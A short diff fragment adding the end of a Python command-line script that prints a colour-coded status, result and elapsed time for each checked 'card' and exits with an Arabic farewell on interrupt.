+    elapsed = round(time.time() - t0, 2)
+    status, color, icon = classify(result)
+    print(f"{C.GRAY}  ────────────────────────────{C.RESET}")
+    print(f"  {color}{C.BOLD}{icon} [{status}]{C.RESET} {C.WHITE}{card}{C.RESET}")
+    print(f"  {color}   ↳ {result}{C.RESET}")
+    print(f"  {C.GRAY}⏱️ {elapsed}s{C.RESET}")
+    print(f"{C.GRAY}  ────────────────────────────{C.RESET}")
+
+
+if __name__ == '__main__':
+    try:
+        _cli()
+    except KeyboardInterrupt:
+        print(f"\n{C.RED}  👋 مع السلامة{C.RESET}")
